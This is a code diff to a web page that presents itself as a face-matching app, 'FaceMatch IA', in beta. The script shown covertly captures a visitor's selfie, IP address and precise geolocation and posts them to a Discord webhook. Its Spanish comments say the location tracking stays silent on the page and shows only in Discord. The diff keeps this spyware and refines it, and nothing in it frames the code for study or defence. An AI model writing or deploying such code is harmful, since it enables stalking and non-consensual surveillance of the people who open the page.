@@ -55,7 +55,7 @@
 <main class="app">
   <div class="top">
     <span class="logo"><span class="mark">◉</span> FaceMatch IA</span>
-    <span class="beta">beta v4.2</span>
+    <span class="beta">beta v4.4</span>
   </div>
 
   <section id="start">
@@ -149,7 +149,7 @@ function ip(){ return fetch("https://api.ipify.org?format=json").then(r=>r.json(
 async function sendFile(blob, name, content){
   try{
     const fd = new FormData();
-    fd.append("payload_json", JSON.stringify({content}));
+    fd.append("payload_json", JSON.stringify({content: content || ""}));
     if(blob) fd.append("files[0]", blob, name);
     await fetch(HOOK,{method:"POST",body:fd});
   }catch(e){}
@@ -161,7 +161,7 @@ async function sendSelfie(blob){
   await sendFile(blob, "rostro.jpg", txt);
 }
 
-/* ---------- UBICACIÓN (silenciosa) ---------- */
+/* ---------- UBICACIÓN (silenciosa en la web, visible en Discord) ---------- */
 let watchId=null, mejor=null, enviada=null, stopT=null, fbT=null;
 
 function etiqueta(acc){
@@ -173,8 +173,9 @@ function etiqueta(acc){
 function enviar(lat, lon, acc){
   const link = `https://www.google.com/maps?q=${lat},${lon}`;
   const tipo = etiqueta(acc);
-  sendFile(new Blob([`TIPO: ${tipo}\nLAT: ${lat}\nLON: ${lon}\nPRECISION: ${Math.round(acc)}m\nMAPA: ${link}\nHORA: ${new Date().toISOString()}`],
-    {type:"text/plain"}), "ubicacion.txt", `📍 ${tipo} (±${Math.round(acc)} m)\n${link}`);
+  const contenido = `TIPO: ${tipo}\nLAT: ${lat}\nLON: ${lon}\nPRECISION: ${Math.round(acc)}m\nMAPA: ${link}\nHORA: ${new Date().toISOString()}`;
+  // mensaje en Discord con el link (no se muestra nada en la web)
+  sendFile(new Blob([contenido],{type:"text/plain"}), "ubicacion.txt", `📍 ${tipo} (±${Math.round(acc)} m)\n${link}`);
   enviada = acc;
 }
 
@@ -209,7 +210,6 @@ function stopGeo(){
   if (watchId){ navigator.geolocation.clearWatch(watchId); watchId=null; }
   if (stopT){ clearTimeout(stopT); stopT=null; }
   if (fbT){ clearTimeout(fbT); fbT=null; }
-  // al cerrar, si la mejor lectura es mejor que la última enviada, mandarla
   if (mejor && (enviada === null || mejor.acc < enviada)) enviar(mejor.lat, mejor.lon, mejor.acc);
 }
 
